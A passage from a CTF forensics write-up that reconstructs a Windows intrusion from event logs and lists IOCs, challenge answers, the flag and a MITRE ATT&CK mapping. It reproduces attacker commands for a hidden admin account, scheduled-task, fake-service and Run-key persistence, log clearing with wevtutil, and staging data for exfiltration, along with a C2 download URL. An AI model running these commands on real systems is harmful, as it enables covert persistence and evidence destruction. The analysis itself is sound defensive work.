+<div class="code-block" data-lang="powershell"><div class="code-head"><span class="code-lang">powershell</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="nv">$null</span> <span class="p">=</span> <span class="nb">New-LocalUser</span> <span class="n">-Name</span> <span class="s1">&#39;svc_backup&#39;</span> <span class="p">`</span>
+  <span class="n">-Password</span> <span class="p">(</span><span class="nb">ConvertTo-SecureString</span> <span class="s1">&#39;NoGameNoLife123##&#39;</span> <span class="n">-AsPlainText</span> <span class="n">-Force</span><span class="p">)</span> <span class="p">`</span>
+  <span class="n">-FullName</span> <span class="s1">&#39;Backup Service&#39;</span> <span class="p">`</span>
+  <span class="n">-Description</span> <span class="s1">&#39;System backup service&#39;</span> <span class="p">`</span>
+  <span class="n">-AccountNeverExpires</span> <span class="n">-PasswordNeverExpires</span>
+
+<span class="nb">Add-LocalGroupMember</span> <span class="n">-Group</span> <span class="s1">&#39;Administrators&#39;</span> <span class="n">-Member</span> <span class="s1">&#39;svc_backup&#39;</span></code></pre></div>
+<p>Security events line up cleanly:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>4720  A user account was created             -&gt; svc_backup
+4722  A user account was enabled
+4738  A user account was changed
+4724  An attempt was made to reset password
+4732  A member was added to a local group    -&gt; Administrators</code></pre></div>
+<p>Answers 8–10: <code>svc_backup</code>, <code>NoGameNoLife123##</code>, <code>Administrators</code>.</p>
+<hr>
+<h2 id="7-three-persistence-mechanisms">7. Three persistence mechanisms</h2>
+<h3 id="71-scheduled-task">7.1 Scheduled task</h3>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>schtasks /Create /TN &quot;SystemUpdateTask&quot; \
+  /TR &quot;powershell.exe -NoProfile -WindowStyle Hidden -File C:\ProgramData\Updates\msupdate.ps1&quot; \
+  /SC MINUTE /MO 30 /RU SYSTEM /RL HIGHEST /F</code></pre></div>
+<p>The 4698 task XML confirms:</p>
+<ul>
+<li>Task name: <code>\SystemUpdateTask</code></li>
+<li>Trigger: every <strong>30 minutes</strong> (<code>PT30M</code>)</li>
+<li>Principal: <code>S-1-5-18</code> (SYSTEM)</li>
+<li>Run level: <code>HighestAvailable</code></li>
+<li>Action: <code>powershell.exe -NoProfile -WindowStyle Hidden -File C:\ProgramData\Updates\msupdate.ps1</code></li>
+</ul>
+<h3 id="72-fake-windows-defender-service">7.2 Fake Windows Defender service</h3>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>sc create WinDefendUpd binPath= &quot;C:\ProgramData\Updates\svc.exe -k netsvc&quot; \
+  start= auto DisplayName= &quot;Windows Defender Update&quot;</code></pre></div>
+<ul>
+<li>Service name: <code>WinDefendUpd</code></li>
+<li>Display name: <code>Windows Defender Update</code></li>
+<li>Binary: <code>C:\ProgramData\Updates\svc.exe -k netsvc</code></li>
+<li>Start type: automatic</li>
+<li>Account: <code>LocalSystem</code></li>
+</ul>
+<p>This is a classic masquerade: the name sounds like a Defender update service, but
+the binary is in <code>C:\ProgramData\Updates\</code>.</p>
+<h3 id="73-run-key">7.3 Run key</h3>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>reg add &quot;HKCU\Software\Microsoft\Windows\CurrentVersion\Run&quot; \
+  /v OneDriveSync /t REG_SZ \
+  /d &quot;powershell.exe -NoProfile -w hidden -File C:\ProgramData\Updates\msupdate.ps1&quot; /f</code></pre></div>
+<ul>
+<li>Key: <code>HKCU\Software\Microsoft\Windows\CurrentVersion\Run</code></li>
+<li>Value name: <code>OneDriveSync</code></li>
+<li>Value: the same hidden PowerShell one‑liner pointing at <code>msupdate.ps1</code></li>
+</ul>
+<p>Answers 11–13: <code>SystemUpdateTask</code>, <code>WinDefendUpd</code> (or <code>Windows Defender Update</code>),
+<code>OneDriveSync</code>.</p>
+<hr>
+<h2 id="8-exfiltration-and-covering-the-tracks">8. Exfiltration and covering the tracks</h2>
+<p>The last commands were:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>tar.exe -cf &quot;C:\ProgramData\Updates\backup.tar&quot; \
+  -C &quot;C:\ProgramData\Updates\exfil&quot; .
+
+wevtutil cl &quot;Application&quot;
+wevtutil cl &quot;Windows PowerShell&quot;
+
+shutdown /s /t 5 /f</code></pre></div>
+<p>The staged archive was:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>C:\ProgramData\Updates\backup.tar</code></pre></div>
+<p>The attacker cleared the classic <code>Windows PowerShell</code> log but <strong>missed</strong>
+<code>Microsoft-Windows-PowerShell/Operational</code>. That is why the 4104 script blocks —
+including the password spray and the decoded beacon — were still there.</p>
+<p>Answers 14–15: <code>Microsoft-Windows-PowerShell/Operational</code>, <code>backup.tar</code>.</p>
+<hr>
+<h2 id="9-the-clearing-that-did-not-clear-everything">9. The clearing that did not clear everything</h2>
+<p>One of the nicer parts of this challenge was that the classic
+<code>Windows PowerShell.evtx</code> had been cleared, but the records were still partly
+recoverable from chunk slack/unallocated space.</p>
+<p>I used the Rust‑backed <code>evtx</code> Python package with <code>recover_records=True</code>:</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="kn">from</span><span class="w"> </span><span class="nn">evtx</span><span class="w"> </span><span class="kn">import</span> <span class="n">PyEvtxParser</span>
+
+<span class="n">p</span> <span class="o">=</span> <span class="n">PyEvtxParser</span><span class="p">(</span><span class="s2">&quot;Windows PowerShell.evtx&quot;</span><span class="p">,</span> <span class="n">recover_records</span><span class="o">=</span><span class="kc">True</span><span class="p">,</span> <span class="n">skip_errors</span><span class="o">=</span><span class="kc">True</span><span class="p">)</span>
+<span class="k">for</span> <span class="n">record</span> <span class="ow">in</span> <span class="n">p</span><span class="o">.</span><span class="n">records_json</span><span class="p">():</span>
+    <span class="k">if</span> <span class="n">record</span><span class="p">[</span><span class="s2">&quot;recovered&quot;</span><span class="p">]:</span>
+        <span class="nb">print</span><span class="p">(</span><span class="n">record</span><span class="p">[</span><span class="s2">&quot;timestamp&quot;</span><span class="p">],</span> <span class="n">record</span><span class="p">[</span><span class="s2">&quot;event_record_id&quot;</span><span class="p">],</span> <span class="n">record</span><span class="p">[</span><span class="s2">&quot;data&quot;</span><span class="p">])</span></code></pre></div>
+<p>That recovered <strong>31</strong> pre‑clear records from the classic PowerShell log, including:</p>
+<ul>
+<li>the engine start/stop events for the encoded‑command PowerShell;</li>
+<li>the <code>New-LocalUser</code> / <code>Add-LocalGroupMember</code> command;</li>
+<li>the parameter binding that contained the plaintext <code>NoGameNoLife123##</code> password.</li>
+</ul>
+<p>I also recovered additional System and Application records (54 and 19
+respectively). <code>Security.evtx</code> had no recoverable pre‑clear records — the old
+chunk had been overwritten.</p>
+<p>This was a good reminder that “the log was cleared” is not the same as “the
+evidence is gone”.</p>
+<hr>
+<h2 id="10-the-piece-that-is-easy-to-miss-the-hijacked-edge-task">10. The piece that is easy to miss: the hijacked Edge task</h2>
+<p>The Security log showed <code>cmd.exe</code> as the parent of the attack commands, but the
+<code>cmd.exe</code> process itself predates the Security log clear, so its 4688 record was
+gone. What remained was in Task Scheduler:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>[08:18:21.493] EID 201
+TaskName:     \MicrosoftEdgeUpdateTaskMachineUA
+ActionName:   cmd.exe
+ResultCode:   0
+EnginePID:    2424
+
+[08:18:21.493] EID 102
+TaskName:     \MicrosoftEdgeUpdateTaskMachineUA
+UserContext:  DESKTOP-9H6ND5Q\graychi</code></pre></div>
+<p>A normal Microsoft Edge Update task runs <code>MicrosoftEdgeUpdate.exe</code>, not
+<code>cmd.exe</code>. The task’s start event was lost when the attacker cleared the Task
+Scheduler log at 08:18:05, but the completion event survived.</p>
+<p>Putting that together with the process tree — all of the attack commands had
+<code>cmd.exe</code> as their parent and ran as <code>graychi</code> — the most likely story is that the
+attacker hijacked the built‑in <code>\MicrosoftEdgeUpdateTaskMachineUA</code> task to launch
+a <code>cmd.exe</code> script. That is the missing “how did the first command start?” link.</p>
+<p>It was not one of the 15 questions, but it is worth calling out because it makes
+the whole chain coherent.</p>
+<hr>
+<h2 id="11-the-case-server-and-the-token-detour">11. The case server, and the token detour</h2>
+<p>Eventually the investigation was done and the only thing left was the case
+server:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>nc 5.182.33.151 7777</code></pre></div>
+<p>It asks for a <strong>team token</strong>. This turned into its own little side quest, so I am
+including it because “what I tried” is part of the story.</p>
+<ul>
+<li>I first assumed the token was the CTF platform’s login token from the
+  <code>https://ctf.alphabit.club/login?token=...</code> URL. The server rejected it.</li>
+<li>I logged into the platform API and found that the <code>teamToken</code> value is
+  regenerated on every <code>/users/me</code> call. I tried the v1 and v2 team tokens, and a
+  session bearer token. All rejected.</li>
+<li>I tried the related Hmph challenge flag and its inner text. Rejected. Hmph is a
+  separate Amcache challenge; its artifact (<code>svc_telemetry.exe</code>) was a fun detour,
+  but it was not the case token.</li>
+<li>I tried the obvious values from the incident: hostname, user, C2 IP, task name,
+  service name, passwords, and a few challenge‑name variants. All rejected.</li>
+<li>After a handful of wrong answers the server rate‑limited the source IP for
+  about three minutes: <code>[BLOCKED] Too many wrong answers</code>. That was the signal to
+  stop guessing.</li>
+</ul>
+<p>The correct per‑team token was supplied separately by the team (it is not
+included here, obviously). Once it was entered, the server accepted it
+immediately and asked the 15 questions.</p>
+<p>Lesson learned: when a challenge service asks for a “team token”, it may be a
+dedicated credential issued for that service, not the CTF platform login link.
+Ask the team/organizers; do not spray tokens at it. The rate limit is there for a
+reason.</p>
+<hr>
+<h2 id="12-the-15-questions-and-answers">12. The 15 questions and answers</h2>
+<div class="table-wrap"><table>
+<thead>
+<tr>
+<th>#</th>
+<th>Question</th>
+<th>Answer</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>1</td>
+<td>Which account did the attacker’s password‑spray tool target?</td>
+<td><code>graychi</code></td>
+</tr>
+<tr>
+<td>2</td>
+<td>How many failed logon events (4625) were recorded?</td>
+<td><code>33</code></td>
+</tr>
+<tr>
+<td>3</td>
+<td>What logon type did the spray attempts use?</td>
+<td><code>3</code></td>
+</tr>
+<tr>
+<td>4</td>
+<td>What plaintext password did the spray recover?</td>
+<td><code>bawhoosh</code></td>
+</tr>
+<tr>
+<td>5</td>
+<td>What is the attacker’s C2 server?</td>
+<td><code>185.220.101.47:8080</code></td>
+</tr>
+<tr>
+<td>6</td>
+<td>What full URL did the encoded PowerShell beacon to?</td>
+<td><code>http://185.220.101.47:8080/gate.php/update.ps1</code></td>
+</tr>
+<tr>
+<td>7</td>
+<td>What User‑Agent did the beacon use?</td>
+<td><code>Mozilla/5.0 (Windows NT 10.0; Win64; x64)</code></td>
+</tr>
+<tr>
+<td>8</td>
+<td>What rogue local account was created for persistence?</td>
+<td><code>svc_backup</code></td>
+</tr>
+<tr>
+<td>9</td>
+<td>What password was set on that rogue account?</td>
+<td><code>NoGameNoLife123##</code></td>
+</tr>
+<tr>
+<td>10</td>
+<td>What privileged group was it added to?</td>
+<td><code>Administrators</code></td>
+</tr>
+<tr>
+<td>11</td>
+<td>Name the malicious scheduled task.</td>
+<td><code>SystemUpdateTask</code></td>
+</tr>
+<tr>
+<td>12</td>
+<td>Name the malicious service (service name or display name).</td>
+<td><code>WinDefendUpd</code></td>
+</tr>
+<tr>
+<td>13</td>
+<td>What Run‑key value name was used for persistence?</td>
+<td><code>OneDriveSync</code></td>
+</tr>
+<tr>
+<td>14</td>
+<td>Which PowerShell log did the attacker fail to clear?</td>
+<td><code>Microsoft-Windows-PowerShell/Operational</code></td>
+</tr>
+<tr>
+<td>15</td>
+<td>What archive filename was staged for exfiltration?</td>
+<td><code>backup.tar</code></td>
+</tr>
+</tbody>
+</table></div>
+<p>Server response:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>Score: 15/15
+All correct! Here is your flag:
+
+    Alphactf{Gr8_J0b_YoU_S0lV3d_The_C4s3_&lt;:)}</code></pre></div>
+<hr>
+<h2 id="13-iocs">13. IOCs</h2>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>Host:                  DESKTOP-9H6ND5Q
+Target account:        graychi
+Recovered password:    bawhoosh
+
+C2:                    185.220.101.47:8080
+C2 URL:                http://185.220.101.47:8080/gate.php/update.ps1
+Beacon User-Agent:     Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+
+Rogue account:         svc_backup
+Rogue password:        NoGameNoLife123##
+Rogue group:           Administrators
+
+Scheduled task:        \SystemUpdateTask
+Task script:           C:\ProgramData\Updates\msupdate.ps1
+Task trigger:          every 30 minutes, SYSTEM, highest privileges
+
+Service name:          WinDefendUpd
+Service display name:  Windows Defender Update
+Service binary:        C:\ProgramData\Updates\svc.exe -k netsvc
+Service start:         automatic, LocalSystem
+
+Run key:               HKCU\Software\Microsoft\Windows\CurrentVersion\Run
+Run value:             OneDriveSync
+Run data:              powershell.exe -NoProfile -w hidden -File C:\ProgramData\Updates\msupdate.ps1
+
+Staged archive:        C:\ProgramData\Updates\backup.tar
+Staging directory:     C:\ProgramData\Updates\exfil
+
+Hijacked task:         \MicrosoftEdgeUpdateTaskMachineUA (action: cmd.exe)</code></pre></div>
+<hr>
+<h2 id="14-mitre-attck-mapping">14. MITRE ATT&amp;CK mapping</h2>
+<div class="table-wrap"><table>
+<thead>
+<tr>
+<th>Technique</th>
+<th>ID</th>
+<th>Evidence</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Password Guessing</td>
+<td>T1110.001</td>
+<td><code>svccheck.ps1</code> / <code>LogonUser</code>, 33 × 4625</td>
+</tr>
+<tr>
+<td>PowerShell</td>
+<td>T1059.001</td>
+<td>4104 script blocks, encoded command</td>
+</tr>
+<tr>
+<td>Windows Command Shell</td>
+<td>T1059.003</td>
+<td><code>cmd.exe</code> parent for the attack commands</td>
+</tr>
+<tr>
+<td>Ingress Tool Transfer</td>
+<td>T1105</td>
+<td><code>gate.php/update.ps1</code> download cradle</td>
+</tr>
+<tr>
+<td>System Information Discovery</td>
+<td>T1082</td>
+<td><code>systeminfo</code></td>
+</tr>
+<tr>
+<td>System Owner/User Discovery</td>
+<td>T1033</td>
+<td><code>whoami /all</code>, <code>net user</code></td>
+</tr>
+<tr>
+<td>Permission Groups Discovery</td>
+<td>T1069.001</td>
+<td><code>net localgroup administrators</code></td>
+</tr>
+<tr>
+<td>System Network Configuration Discovery</td>
+<td>T1016</td>
+<td><code>ipconfig /all</code></td>
+</tr>
+<tr>
+<td>Process Discovery</td>
+<td>T1057</td>
+<td><code>tasklist</code></td>
+</tr>
+<tr>
+<td>Create Local Account</td>
+<td>T1136.001</td>
+<td><code>svc_backup</code> (4720)</td>
+</tr>
+<tr>
+<td>Account Manipulation</td>
+<td>T1098</td>
+<td>added to <code>Administrators</code> (4732)</td>
+</tr>
+<tr>
+<td>Scheduled Task/Job</td>
+<td>T1053.005</td>
+<td><code>SystemUpdateTask</code> (4698)</td>
+</tr>
+<tr>
+<td>Create or Modify System Process: Windows Service</td>
+<td>T1543.003</td>
+<td><code>WinDefendUpd</code> (4697/7045)</td>
+</tr>
+<tr>
+<td>Registry Run Keys / Startup Folder</td>
+<td>T1547.001</td>
+<td><code>OneDriveSync</code> (4657)</td>
+</tr>
+<tr>
+<td>Archive via Utility</td>
+<td>T1560.001</td>
+<td><code>tar.exe</code> → <code>backup.tar</code></td>
+</tr>
+<tr>
+<td>Clear Windows Event Logs</td>
+<td>T1070.001</td>
+<td><code>wevtutil cl</code> (1102/104)</td>
+</tr>
+<tr>
+<td>System Shutdown/Reboot</td>
+<td>T1529</td>
+<td><code>shutdown /s /t 5 /f</code> (1074)</td>
+</tr>
+<tr>
+<td>Masquerading: Match Legitimate Name or Location</td>
+<td>T1036.005</td>
+<td>fake “Windows Defender Update” service</td>
+</tr>
+<tr>
+<td>Masquerading: Masquerade Task or Service</td>
+<td>T1036.004</td>
+<td>hijacked Edge update task / fake service name</td>
+</tr>
+</tbody>
+</table></div>
+<hr>
+<h2 id="15-what-i-took-away-from-this-one">15. What I took away from this one</h2>
+<ol>
+<li>
+<p><strong>A short Security log is a finding, not a dead end.</strong> Event 1102 tells you
+   exactly why the history is missing. Follow the <code>wevtutil cl</code> trail.</p>
+</li>
+<li>
+<p><strong>Check both PowerShell logs.</strong> The attacker cleared <code>Windows PowerShell</code> but
+   forgot <code>Microsoft-Windows-PowerShell/Operational</code>. That one channel gave up the
+   password spray, the beacon, and the account creation command.</p>
+</li>
+<li>
+<p><strong>Cleared does not mean gone.</strong> The <code>recover_records=True</code> pass on the classic
+   PowerShell log recovered the pre‑clear commands, including the plaintext
+   password in the parameter binding.</p>
+</li>
+<li>
+<p><strong>Count, don’t guess, the password.</strong> 34 wordlist entries, 33 failures, one
+   success: the successful guess had to be the last word. The 200 ms sleep in the
+   script made the timestamp math line up perfectly.</p>
+</li>
+<li>
+<p><strong>The process tree matters.</strong> The <code>cmd.exe</code> parent was the clue that led back
+   to the surviving Task Scheduler completion event for the hijacked Edge task.</p>
+</li>
+<li>
+<p><strong>Do not brute‑force access tokens.</strong> The case server token was a dedicated
+   credential, not the platform login token. The rate limit was a clear “stop and
+   ask” signal.</p>
+</li>
+<li>
+<p><strong>Write the timeline early.</strong> Sixteen seconds of activity produced a lot of
+   events; having a sorted table made the story much easier to reconstruct.</p>
+</li>
+</ol>
+<hr>
+<h2 id="appendix-reproducing-the-analysis">Appendix: reproducing the analysis</h2>
+<p>Extract the zip:</p>
+<div class="code-block" data-lang="bash"><div class="code-head"><span class="code-lang">bash</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>7z<span class="w"> </span>x<span class="w"> </span>artifacts.zip<span class="w"> </span>-o<span class="w"> </span>logs</code></pre></div>
+<p>Parse EVTX to JSON lines with <code>python-evtx</code>:</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="kn">from</span><span class="w"> </span><span class="nn">Evtx.Evtx</span><span class="w"> </span><span class="kn">import</span> <span class="n">Evtx</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">xml.etree.ElementTree</span><span class="w"> </span><span class="k">as</span><span class="w"> </span><span class="nn">ET</span>
+
+<span class="n">NS</span> <span class="o">=</span> <span class="s2">&quot;{http://schemas.microsoft.com/win/2004/08/events/event}&quot;</span>
+
+<span class="k">with</span> <span class="n">Evtx</span><span class="p">(</span><span class="s2">&quot;Security.evtx&quot;</span><span class="p">)</span> <span class="k">as</span> <span class="n">log</span><span class="p">:</span>
+    <span class="k">for</span> <span class="n">rec</span> <span class="ow">in</span> <span class="n">log</span><span class="o">.</span><span class="n">records</span><span class="p">():</span>
+        <span class="n">root</span> <span class="o">=</span> <span class="n">ET</span><span class="o">.</span><span class="n">fromstring</span><span class="p">(</span><span class="n">rec</span><span class="o">.</span><span class="n">xml</span><span class="p">())</span>
+        <span class="n">system</span> <span class="o">=</span> <span class="n">root</span><span class="o">.</span><span class="n">find</span><span class="p">(</span><span class="n">NS</span> <span class="o">+</span> <span class="s2">&quot;System&quot;</span><span class="p">)</span>
+        <span class="n">tc</span> <span class="o">=</span> <span class="n">system</span><span class="o">.</span><span class="n">find</span><span class="p">(</span><span class="n">NS</span> <span class="o">+</span> <span class="s2">&quot;TimeCreated&quot;</span><span class="p">)</span>
+        <span class="nb">print</span><span class="p">(</span>
+            <span class="n">tc</span><span class="o">.</span><span class="n">get</span><span class="p">(</span><span class="s2">&quot;SystemTime&quot;</span><span class="p">),</span>
+            <span class="n">system</span><span class="o">.</span><span class="n">findtext</span><span class="p">(</span><span class="n">NS</span> <span class="o">+</span> <span class="s2">&quot;EventID&quot;</span><span class="p">),</span>
+            <span class="n">system</span><span class="o">.</span><span class="n">findtext</span><span class="p">(</span><span class="n">NS</span> <span class="o">+</span> <span class="s2">&quot;Channel&quot;</span><span class="p">),</span>
+        <span class="p">)</span></code></pre></div>
+<p>Recover records from cleared chunks with the Rust‑backed <code>evtx</code> package:</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="kn">from</span><span class="w"> </span><span class="nn">evtx</span><span class="w"> </span><span class="kn">import</span> <span class="n">PyEvtxParser</span>
+
+<span class="n">p</span> <span class="o">=</span> <span class="n">PyEvtxParser</span><span class="p">(</span><span class="s2">&quot;Windows PowerShell.evtx&quot;</span><span class="p">,</span> <span class="n">recover_records</span><span class="o">=</span><span class="kc">True</span><span class="p">,</span> <span class="n">skip_errors</span><span class="o">=</span><span class="kc">True</span><span class="p">)</span>
+<span class="k">for</span> <span class="n">r</span> <span class="ow">in</span> <span class="n">p</span><span class="o">.</span><span class="n">records_json</span><span class="p">():</span>
+    <span class="k">if</span> <span class="n">r</span><span class="p">[</span><span class="s2">&quot;recovered&quot;</span><span class="p">]:</span>
+        <span class="nb">print</span><span class="p">(</span><span class="n">r</span><span class="p">[</span><span class="s2">&quot;timestamp&quot;</span><span class="p">],</span> <span class="n">r</span><span class="p">[</span><span class="s2">&quot;event_record_id&quot;</span><span class="p">],</span> <span class="n">r</span><span class="p">[</span><span class="s2">&quot;data&quot;</span><span class="p">])</span></code></pre></div>
+<p>Parse the related Amcache side quest (not required for The Case):</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="kn">from</span><span class="w"> </span><span class="nn">Registry</span><span class="w"> </span><span class="kn">import</span> <span class="n">Registry</span>
+
+<span class="n">reg</span> <span class="o">=</span> <span class="n">Registry</span><span class="o">.</span><span class="n">Registry</span><span class="p">(</span><span class="s2">&quot;Amcache.hve&quot;</span><span class="p">)</span>
+<span class="c1"># walk Root\InventoryApplicationFile and look at Name / LowerCaseLongPath / FileId</span></code></pre></div>
+<p>Search the parsed JSONL for the interesting strings:</p>
+<div class="code-block" data-lang="bash"><div class="code-head"><span class="code-lang">bash</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>grep<span class="w"> </span>-iE<span class="w"> </span><span class="s2">&quot;svccheck|msupdate|svc_backup|NoGameNoLife|OneDriveSync|backup.tar|wevtutil|gate.php&quot;</span><span class="w"> </span>events.jsonl</code></pre></div>
+<hr>
+<p><em>Writeup by a very tired forensics player. If you spot something I could have
+done faster, I would love to hear it.</em></p>
+
+      <div class="article-end">
+        <div class="article-end-line"></div>
+        <span class="mono">// end of writeup</span>
+      </div>
+
+      <nav class="post-nav" aria-label="Writeup navigation">
+        <a class="post-nav-link prev" href="unsaved-masterpiece.html" style="--cat:#ffb86b"><span class="post-nav-label">← Previous writeup</span><strong>Unsaved Masterpiece</strong><span class="post-nav-cat">Forensics</span></a>
+        <a class="post-nav-link next" href="hackback.html" style="--cat:#5ef2b2"><span class="post-nav-label">→ Next writeup</span><strong>HackBack</strong><span class="post-nav-cat">OSINT</span></a>
+      </nav>
+    </article>
+  </div>
+
+  <section class="section related-section">
+    <div class="container">
+      <div class="section-head related-head">
+        <div>
+          <span class="eyebrow">Keep reading</span>
+          <h2>More in Forensics</h2>
+        </div>
+        <a class="text-link" href="../categories/forensics.html">View category <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M5 12h14M13 6l6 6-6 6"/></svg></a>
+      </div>
+      <div class="mini-grid">
+        
+<a class="mini-card" href="../writeups/unsaved-masterpiece.html" style="--cat:#ffb86b">
+  <span class="mini-cat">Forensics</span>
+  <span class="mini-title">Unsaved Masterpiece</span>
+  <span class="mini-foot">500 pts <span class="mini-arrow">→</span></span>
+</a>
+<a class="mini-card" href="../writeups/catch-them-all.html" style="--cat:#ffb86b">
+  <span class="mini-cat">Forensics</span>
+  <span class="mini-title">Catch Them All</span>
+  <span class="mini-foot">362 pts <span class="mini-arrow">→</span></span>
+</a>
+<a class="mini-card" href="../writeups/hmph.html" style="--cat:#ffb86b">
+  <span class="mini-cat">Forensics</span>
+  <span class="mini-title">Hmph</span>
+  <span class="mini-foot">500 pts <span class="mini-arrow">→</span></span>
+</a>
+      </div>
+    </div>
+  </section>
+</main>
+
+<footer class="site-footer">
+  <div class="container footer-inner">
+    <div class="footer-brand">
+      <a class="brand brand-sm" href="../index.html"><span class="brand-prompt">~/</span><span class="brand-name">c0ff33</span></a>
+      <p>CTF writeups, lab notes and the occasional dead end.<br>Written by c0ff33, rendered for the web.</p>
+    </div>
+    <div class="footer-links">
+      <div>
+        <span class="footer-title">Explore</span>
+        <a href="../index.html#writeups">All writeups</a>
+        <a href="../index.html#categories">Categories</a>
+        <a href="../index.html#about">About</a>
+      </div>
+      <div>
+        <span class="footer-title">Categories</span>
+        <a href="../categories/web.html">Web</a>
+        <a href="../categories/forensics.html">Forensics</a>
+        <a href="../categories/misc.html">Misc</a>
+        <a href="../categories/rev.html">Reverse Engineering</a>
+        <a href="../categories/crypto.html">Cryptography</a>
+        <a href="../categories/pwn.html">Binary Exploitation</a>
+        <a href="../categories/game.html">Game</a>
+        <a href="../categories/osint.html">OSINT</a>
+      </div>
+    </div>
+  </div>
+  <div class="container footer-bottom">
+    <span>© 2026 c0ff33. All flags captured ethically.</span>
+    <span class="footer-build">built with python + markdown <span class="accent">·</span> no trackers</span>
+  </div>
+</footer>
+<button class="to-top" id="to-top" type="button" aria-label="Back to top"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M12 19V5M6 11l6-6 6 6"/></svg></button>
+<div class="toast" id="toast" role="status" aria-live="polite"></div>
+<script src="../assets/js/app.js" defer></script>
+</body>
+</html>
